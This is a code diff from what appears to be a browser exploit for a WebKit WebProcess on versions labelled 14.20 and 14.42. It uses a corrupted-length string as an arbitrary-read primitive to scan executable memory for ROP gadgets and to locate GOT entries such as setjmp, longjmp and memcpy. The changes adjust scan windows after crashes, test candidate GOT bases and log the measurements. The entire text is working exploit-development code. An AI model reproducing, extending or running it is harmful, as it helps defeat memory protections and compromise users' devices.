@@ -26,18 +26,32 @@ const PAGE_SIZE = 0x1000;
 // The Stage-2 corrupted string has m_length ~0x10FFFF, so one P45 redirect
 // can read at most 0x100000 bytes safely.
 const TEXT_SCAN_CHUNK = 0x100000;
-// Text window A: around the clientAP vtable slot 4 code pointer
-// (14.20 slot4 = module+0x4021750; pop/ret/store gadgets are within +-3 MiB).
-const SLOT4_WIN_BACK = 0x400000;
-const SLOT4_WIN_FWD = 0x1000000;
+// Text window A: from the clientAP vtable slot 4 code pointer forward.
+// 14.20 slot4 = module+0x4021750 and the pop/ret/store gadgets are at
+// slot4+0x1d72a .. slot4+0x292abc. Do not scan below slot4: 14.42 slot4 is
+// 0x4009c20, and slot4-0x400000 (0x3c09c20) is below the text segment
+// (starts near 0x4000000), which crashed the WebProcess on the first try.
+const SLOT4_WIN_BACK = 0x0;
+const SLOT4_WIN_FWD = 0x400000;
 // Text window B: end of text near VT (14.20 pivot/capture at VT-0x6c86f5).
+// End at delta -0x6c1000 (RVA ~0x6ae0de8, near 14.20 text end 0x6ae0000).
 const TAIL_WIN_START = 0x740000;
-const TAIL_WIN_END = 0x640000;
+const TAIL_WIN_END = 0x6c1000;
 // GOT window: VT + 0x100000 .. VT + 0x200000 (1 MiB). 14.20 GOT is at
 // VT + 0x1cf000; the chain reads up to +0x4fd0 from there. The next 1 MiB
 // window (+0x200000) crashed the WebProcess on 14.42, so stay in this one.
 const GOT_WIN_BACK = 0x100000;
 const GOT_WIN_LEN = 0x100000;
+// Candidate GOT base deltas from VT (14.20 = 0x1cf000). The 14.42 scan
+// data is consistent with the GOT moving by +0x1000, so test nearby bases
+// while the 1 MiB window is already in hand (no extra cycles).
+const GOT_BASE_CANDIDATES = [0x1ce000, 0x1cf000, 0x1d0000, 0x1d1000, 0x1d2000];
+const GOT_CAND_OFFSETS = [
+  ['s12', 0x60], ['s14', 0x70], ['s16', 0x80], ['s20', 0xa0],
+  ['s336', 0xa80], ['s392', 0xc40],
+  ['lj', 0x2828], ['errno', 0x2950], ['strerror', 0x2970],
+  ['sj', 0x3e38], ['req', 0x46f8], ['memcpy', 0x4fd0],
+];
 const LIB_LO = 0x800000000;
 const LIB_HI = 0x900000000;
 // Module-like value filter for GOT classification (margin around VT).
@@ -714,6 +728,17 @@ function fr_scan_got() {
   const chunk = Math.min(TEXT_SCAN_CHUNK, Number(fr_corrupted.length) || TEXT_SCAN_CHUNK);
   const chunks = Math.ceil(GOT_WIN_LEN / chunk);
   const ext = [];
+  const wantMap = new Map();
+  const wantHits = new Map();
+  for (let i = 0; i < GOT_BASE_CANDIDATES.length; i++) {
+    const base = GOT_BASE_CANDIDATES[i];
+    wantHits.set(base, {});
+    for (let k = 0; k < GOT_CAND_OFFSETS.length; k++) {
+      const slot = base + GOT_CAND_OFFSETS[k][1];
+      if (!wantMap.has(slot)) wantMap.set(slot, []);
+      wantMap.get(slot).push({ base: base, name: GOT_CAND_OFFSETS[k][0] });
+    }
+  }
   let moduleCount = 0;
   let nonzero = 0;
   let total = 0;
@@ -738,6 +763,10 @@ function fr_scan_got() {
         ((fr_corrupted.charCodeAt(j + 6) & 255) << 16) |
         ((fr_corrupted.charCodeAt(j + 7) & 255) << 24);
       const value = (hi >>> 0) * 4294967296 + (v >>> 0);
+      const want = wantMap.get(GOT_WIN_BACK + off + j);
+      if (want) {
+        for (let wi = 0; wi < want.length; wi++) wantHits.get(want[wi].base)[want[wi].name] = value;
+      }
       if (value === 0) continue;
       nonzero++;
       if (fr_is_module_like(value)) {
@@ -816,6 +845,58 @@ function fr_scan_got() {
         '|firstSlotDelta=0x' + bestCluster.entries[0].slot.toString(16) +
         '|last=' + hex64(bestCluster.entries[bestCluster.entries.length - 1].value),
     );
+    for (let i = 0; i < bestCluster.entries.length && i < 36; i += 6) {
+      fr_log(
+        'MEASURE-LK-CL-' + (i / 6),
+        bestCluster.entries
+          .slice(i, i + 6)
+          .map((e) => '0x' + e.slot.toString(16) + '@' + hex64(e.value))
+          .join(','),
+      );
+    }
+  }
+  for (let i = 0; i < GOT_BASE_CANDIDATES.length; i++) {
+    const base = GOT_BASE_CANDIDATES[i];
+    const h = wantHits.get(base);
+    const fields = GOT_CAND_OFFSETS.map(
+      (q) => q[0] + '=0x' + q[1].toString(16) + '@' + hex64(h[q[0]] || 0),
+    ).join('|');
+    const lj = h.lj || 0;
+    const sj = h.sj || 0;
+    fr_log(
+      'MEASURE-GOT-CAND-0x' + base.toString(16),
+      fields +
+        '|ljMinusSj=' + offhex(lj - sj) +
+        '|ljLib=' + (fr_is_lib_ptr(lj) ? 1 : 0) +
+        '|sjLib=' + (fr_is_lib_ptr(sj) ? 1 : 0),
+    );
+  }
+  // Find setjmp/longjmp-like GOT pairs: close values (0x50 apart in 14.20)
+  // at two slots 0x1610 apart (GOT+0x3e38 vs GOT+0x2828).
+  const pairStrict = [];
+  const pairHits = [];
+  for (let i = 0; i < sorted.length; i++) {
+    for (let j = i + 1; j < sorted.length; j++) {
+      const dv = sorted[j].value - sorted[i].value;
+      if (dv > 0x200) break;
+      const ds = Math.abs(sorted[j].slot - sorted[i].slot);
+      if (dv > 0 && ds >= 0x400 && ds <= 0x4000) {
+        const text =
+          '0x' + sorted[i].slot.toString(16) + '@' + hex64(sorted[i].value) +
+          '~0x' + sorted[j].slot.toString(16) + '@' + hex64(sorted[j].value) +
+          '|dv=' + offhex(dv) + '|ds=' + offhex(sorted[j].slot - sorted[i].slot);
+        if (dv === 0x50 && ds === 0x1610 && pairStrict.length < 12) pairStrict.push(text);
+        if (pairHits.length < 36) pairHits.push(text);
+      }
+    }
+  }
+  fr_log('MEASURE-GOT-PAIR-STRICT-COUNT', String(pairStrict.length));
+  for (let i = 0; i < pairStrict.length && i < 12; i += 3) {
+    fr_log('MEASURE-GOT-PAIR-STRICT-' + (i / 3), pairStrict.slice(i, i + 3).join(' | '));
+  }
+  fr_log('MEASURE-GOT-PAIR-COUNT', String(pairHits.length));
+  for (let i = 0; i < pairHits.length && i < 18; i += 3) {
+    fr_log('MEASURE-GOT-PAIR-' + (i / 3), pairHits.slice(i, i + 3).join(' | '));
   }
 }
 //#endregion
@@ -914,6 +995,11 @@ async function fr_scan_text() {
       const off = ci * chunk;
       const len = Math.min(chunk, size - off);
       const addr = startAbs + off;
+      if (len > Number(fr_corrupted.length)) {
+        fr_log('MEASURE-TEXT-SKIP', label + '|lenTooLong|idx=' + ci + '/' + chunksTotal + '|len=0x' + len.toString(16));
+        flushGadgets(label);
+        return;
+      }
       fr_sync_redirect(addr, 'TEXT-' + label + '-' + ci);
       chunks++;
       const scanEnd = len - 4;
